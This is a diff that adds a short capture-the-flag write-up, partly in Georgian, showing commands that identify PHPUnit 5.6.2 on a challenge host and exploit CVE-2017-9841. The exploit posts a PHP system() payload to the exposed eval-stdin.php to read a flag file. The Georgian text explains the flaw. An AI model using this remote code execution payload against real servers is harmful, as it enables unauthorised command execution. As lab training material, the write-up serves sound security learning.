@@ -1,0 +1,25 @@
+┌──(kali㉿kali)-[~]
+└─$ curl http://34.179.142.63:31642/composer.json
+{
+    "require": {
+        "phpunit/phpunit": "5.6.2"
+    }
+}
+                                                                                                                                                                                           
+┌──(kali㉿kali)-[~]
+└─$ curl http://34.179.142.63:31642/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+                                                                                                                                                                                           curl http://34.179.142.63:31642/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php --data-binary '<?php system("cat /flag.txt"); ?>'
+
+
+დავალების სახელწოდება პირდაპირ მიგვანიშნებს phpunit-ზე,
+ რაც უკვე სერიოზული მინიშნებაა. Php-ში ბიბლიოთეკის სამართავად სტანდარტულად გამოიყენება
+ Composer. Composer.json-ში კი დეველოპერი აღწერს რომელი ბიბლიოთეკები სჭრდება
+ პროექტს და რა ვერსიებით. 
+ჯერ შევამოწმოთ composer.json ფაილის ხელმისაწვდომობა.
+
+ძველი PHPUnit ვერსიები შეიცავს ცნობილ მოწყვლადობას CVE-2017-9841. 
+ამ მოწყვლადობის მიზეზია ფაილი eval-stdin.php , რომელიც თავდაპირველად 
+შეიქმნა მხოლოდ დეველოპმენტის მიზნით. ეს ფაილი
+ იღებს PHP კოდს პირდაპირ request body-დან და ასრულებს მას eval()
+ ფუნქციის საშუალებით.
+
